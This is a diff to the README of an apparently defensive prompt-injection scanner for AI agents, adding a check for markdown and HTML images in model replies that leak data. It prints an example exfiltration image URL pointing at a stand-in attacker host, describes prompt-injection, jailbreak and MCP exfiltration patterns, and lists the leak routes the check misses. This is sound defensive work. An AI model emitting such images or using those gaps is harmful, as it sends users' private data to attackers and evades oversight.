@@ -86,7 +86,7 @@ Put it in this order. Each step removes the most risk for the least work:
 1. **Gate every tool call before it runs** with the [action gate](#pre-execution-action-gate) (`checkAction`). It is deterministic and denies by default, so it still works when the regex scanner misses.
 2. **Scan every tool result, web fetch and RAG chunk** before it enters the model's context (`scanSync`, `scanRAGChunksSync`). Stringify structured results (`JSON.stringify`) first.
 3. **Scan agent config files and MCP tool descriptions** (the CLI works well for this). Treat a clean result as "nothing found", not as proof.
-4. **Scan the model's reply** before it reaches the user or the next tool (`scanOutputSync`). It runs the same detectors as `scanSync`.
+4. **Scan the model's reply** before it reaches the user or the next tool (`scanOutputSync`). It runs the same detectors as `scanSync`, plus a check for images that would leak data when the reply is rendered. List the image hosts you trust in `allowedImageHosts` (see [Output image leaks](#output-image-leaks)).
 
 Pick strictness by trust, not by sensitivity: `strict` for content the agent will obey (config files, tool descriptions), `balanced` for tool results and retrieved documents, `permissive` only for content it merely summarizes.
 
@@ -137,7 +137,7 @@ Versions 0.2.1 to 0.2.17 can report a very large input as clean ([GHSA-vr4h-8mw3
 
 ### Eval Suite
 
-427 curated samples (170 adversarial, 257 benign) covering all 19 shipped detector types across 5 attack categories, including homoglyph-obfuscated payloads, scanner-directed verdict suppression, and leaked-credential near-misses:
+432 curated samples (170 adversarial, 262 benign) covering all 19 shipped detector types across 5 attack categories, including homoglyph-obfuscated payloads, scanner-directed verdict suppression, and leaked-credential near-misses:
 
 | Strictness   | Detection Rate (regex) | False Positive Rate |
 | ------------ | ---------------------- | ------------------- |
@@ -199,6 +199,7 @@ const armor = await AgentArmor.create({
     jailbreakPatterns: true, // Known jailbreak sequence detection
     exfiltrationURLs: true, // Data exfiltration patterns
     privilegeEscalation: true, // Sub-agent spawning triggers
+    outputImageLeak: true, // Images that leak data from model output (scanOutput only)
   },
   // 'permissive' = only high-confidence threats (91.1% detection)
   // 'balanced'   = recommended default (94.7% detection, 0% FP)
@@ -584,6 +585,27 @@ Each interception point has both sync and async methods:
 | Pre-output     | `scanOutputSync(output)`    | `await scanOutput(output)`      |
 | Multi-turn     | `scanSession(turns)`        | `await scanSessionAsync(turns)` |
 
+### Output image leaks
+
+A chat UI that renders the model's reply as markdown or HTML loads every image in it without a click. If an injected instruction makes the model write `![](https://attacker.example/p.png?q=<private data>)`, the request hands that data to the attacker's server (the zero-click path behind CamoLeak and EchoLeak; OWASP LLM10:2026). `scanOutput` and `scanOutputSync` report an image when all of these are true:
+
+- It is a markdown image (`![alt](url)`, or `![alt][ref]`, `![ref][]` and `![ref]` with a `[ref]: url` definition anywhere in the text), or an HTML `<img>` (`src`, every `srcset` candidate), `<image>` or SVG `<image href>`, or a `<source srcset>`.
+- Its URL leaves the page's own site: an absolute `http` or `https` URL, a protocol-relative `//host/...` URL, or a form a browser reads the same way (`\\host`, `http:host`).
+- The URL has a query string, or a path over 100 characters.
+- Its host is not in `allowedImageHosts`.
+
+```typescript
+const result = armor.scanOutputSync(reply, {
+  allowedImageHosts: ['cdn.example.com', 'img.shields.io'],
+});
+```
+
+Each allow-list entry is a host name, optionally with a scheme or port. Matching is exact and ignores case and a trailing dot: `cdn.example.com` does not allow `img.cdn.example.com`. An entry that is not a host name (a wildcard, a path, `user@host`) throws a `TypeError`. The URL is read as a browser reads it: character references and markdown escapes are resolved, then the WHATWG URL parser finds the host, so `https://cdn.example.com@attacker.example/`, `https://attacker.example\@cdn.example.com/`, percent-encoded hosts and look-alike letters (which become `xn--` hosts) all count as the host they really reach.
+
+Honest replies have such images too: badges (`?style=flat`), charts and CDN images with a version query. So a finding reports at `balanced` and `strict` with confidence 0.6 and severity `high`, not at `permissive`. This is a deliberate exception to the rule that detections with honest look-alikes ship at `strict` only: the allow list is the way to silence trusted hosts. Images inside code spans and fences are reported too, because renderers do not agree on where code ends. The sanitized text replaces the image (and a leaking reference definition) with a warning. Input scanning (`scanSync`, `scanRAGChunksSync`, `scanSession`) does not run this check. Turn it off with `behaviouralControl.outputImageLeak: false`.
+
+What it does not catch: data in a path of 100 characters or less with no query string (`https://attacker.example/p/secret.png`); data spread over many images on an allowed host, one character per image (the CamoLeak shape, which used GitHub's own image proxy); links the user must click; CSS `url()`, `<video poster>`, `<input type=image>`, `<iframe>`, `<link>` and other tags that fetch a URL; and an allowed host that forwards requests elsewhere (an open redirect or an image proxy). It does not follow redirects or look hosts up.
+
 ## Detectors
 
 Phrase matching is English only, so an override written in another language isn't caught (see [the FAQ](#does-it-work-in-languages-other-than-english)). Checks that key on structure instead of words, such as invisible Unicode tag characters and bidi overrides, work on any language.
@@ -612,6 +634,7 @@ Phrase matching is English only, so an override written in another language isn'
 
 - **JailbreakPatternDetector** — Pattern-matches against known jailbreak templates (DAN, role-play bypasses, educational framing exploits, developer mode claims), plus, at `strict` only, an instruction to install a package from a raw URL or git source and then commit, push, merge or publish the result to a protected branch (the Clinejection shape)
 - **ExfiltrationDetector** — Flags instructions that attempt to locate, encode, and transmit context data to external endpoints, and, at `strict` only, instructions to read private repository data and publish it to a public gist or paste (the GitHub MCP attack), and, at `strict` only, instructions hidden in an MCP tool description: read a key file and pass it along, redirect a recipient or add a bcc address, or a marked `<IMPORTANT>` block that conceals a step or names a secret file. At balanced these are not reported, because honest MCP setup guides, XML system prompts and CRM email docs use the same words; scan tool descriptions you did not write at `strict`. At `strict` only, it also flags links to public drop services (paste, request-capture, OAST, file-drop and tunnel hosts such as `pastebin.com`, `webhook.site` and `transfer.sh`) and the C2 shapes built on them: fetching the destination address from one, sending collected data to one, or reaching one after an environment reset (the July 2026 sandbox escape, #98). Placeholder forms such as `https://webhook.site/<your-id>` are excluded; honest bug reports and tunnel docs still flag at `strict`. It also catches markdown images that leak data through the image URL: inline `![](url?data=...)` and reference-style `![alt][ref]` / `![ref][]` / `![ref]` with a `[ref]: url?data=...` definition before or after the image, at any distance, following CommonMark's rules for labels (nested and escaped brackets, line breaks, `\r` line endings, Unicode case folding).
+- **OutputImageLeakDetector** (`scanOutput` and `scanOutputSync` only) — Flags a markdown or HTML image in the model's reply whose URL sends a query string or a long path to a host outside `allowedImageHosts`, at `balanced` and `strict`. See [Output image leaks](#output-image-leaks).
 - **SubAgentSpawningDetector** — Detects instructions that try to instantiate new agents, escalate tool permissions, or inject pipeline steps, plus, at `strict` only, an instruction to re-establish a listener, relay or channel after an environment reset (#99)
 
 ### Transport Integrity (Partial)
